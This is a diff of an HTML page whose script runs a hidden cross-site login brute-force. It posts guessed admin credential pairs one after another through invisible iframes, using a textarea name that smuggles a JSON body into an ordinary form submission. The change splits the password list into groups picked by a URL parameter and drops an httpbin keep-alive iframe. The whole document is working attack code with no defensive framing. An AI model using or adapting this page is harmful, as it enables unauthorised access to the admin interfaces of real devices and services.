@@ -1,13 +1,16 @@
-<!doctype html><meta charset=utf-8><title>q6</title><body>
+<!doctype html><meta charset=utf-8><title>q7</title><body>
 <script>
-const C=[["admin","password"],["admin","muxla123"],["admin","agy123"],["admin","antimuxla"],["admin","admin12345"],["admin","Admin123"],["admin","Admin@123456"],["admin","123456789"],["admin","qwerty"],["admin","hotkey123"],["admin","muxla"],["admin","Muxla123"],["admin","admin2024"],["root","admin123"],["administrator","admin123"]];
-function keep(){
-  try{const fr=document.createElement('iframe');fr.src='https://httpbin.org/delay/10?x='+Date.now();fr.style.display='none';document.body.appendChild(fr);}catch(e){}
-}
-keep();
+const G={
+ '1':[["admin","antimuxla"],["admin","admin12345"],["admin","Admin123"]],
+ '2':[["admin","Admin@123456"],["admin","123456789"],["admin","qwerty"]],
+ '3':[["admin","hotkey123"],["admin","muxla"],["admin","Muxla123"]],
+ '4':[["admin","admin2024"],["root","admin123"],["administrator","admin123"]]
+};
+const g=(new URLSearchParams(location.search)).get('g')||'1';
+const C=G[g]||[];
 let i=0;
 function next(){
-  if(i>=C.length){document.title='done '+Date.now();return;}
+  if(i>=C.length){document.title='done '+g;return;}
   const c=C[i]; const j=i++;
   const nm='f'+j;
   const fr=document.createElement('iframe'); fr.name=nm; fr.id=nm; fr.style.display='none';
@@ -17,10 +20,9 @@ function next(){
   const ta=document.createElement('textarea');
   ta.name='{"username":"'+c[0]+'","password":"'+c[1]+'","x":"'; ta.value='"}';
   f.appendChild(ta); document.body.appendChild(f);
-  document.title='try '+j+' '+c[0]+'/'+c[1];
+  document.title='g'+g+' try '+j+' '+c[0]+'/'+c[1];
   f.submit();
-  setTimeout(next, 1600);
+  setTimeout(next, 1400);
 }
-setTimeout(next, 150);
-setInterval(keep, 8000);
+setTimeout(next, 100);
 </script>
